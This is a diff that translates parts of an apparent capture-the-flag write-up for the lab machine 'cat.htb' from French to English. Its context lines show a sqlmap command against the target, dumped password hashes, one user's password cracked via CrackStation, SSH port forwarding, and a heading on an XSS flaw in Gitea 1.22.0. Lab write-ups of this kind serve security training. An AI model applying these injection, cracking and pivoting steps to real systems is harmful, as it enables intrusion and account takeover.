@@ -167,7 +167,7 @@ sqlmap -u "http://cat.htb/accept_cat.php" --cookie="PHPSESSID=i4cao7dtdfk1bs713p
 
 **Hash recovery**
 
-On obtient les **hashs des mots de passe** des utilisateurs. Voici quelques exemples :
+We obtain the users' **password hashes**. Here are some examples:
 
 ```
 d1bbba3670feb9435c9841e46e60ee2f
@@ -182,7 +182,7 @@ e41ccefa439fc454f7eadbf1f139ed8a
 88e4dceccd48820cf77b5cf6c08698ad
 ```
 
-**Crack des mots de passe**
+**Password cracking**
 
 Using [CrackStation](https://crackstation.net/), we successfully identify the password for user `rosa`:
 
@@ -251,7 +251,7 @@ Services identified
 sudo ssh -L 3000:127.0.0.1:3000 -L 587:127.0.0.1:587 -L 25:127.0.0.1:25 axel@cat.htb
 ```
 
-### Vulnerability XSS sur Gitea (v1.22.0)
+### XSS Vulnerability in Gitea v1.22.0
 
 Sur `http://localhost:3000` ➜ **Gitea** accessible.
 
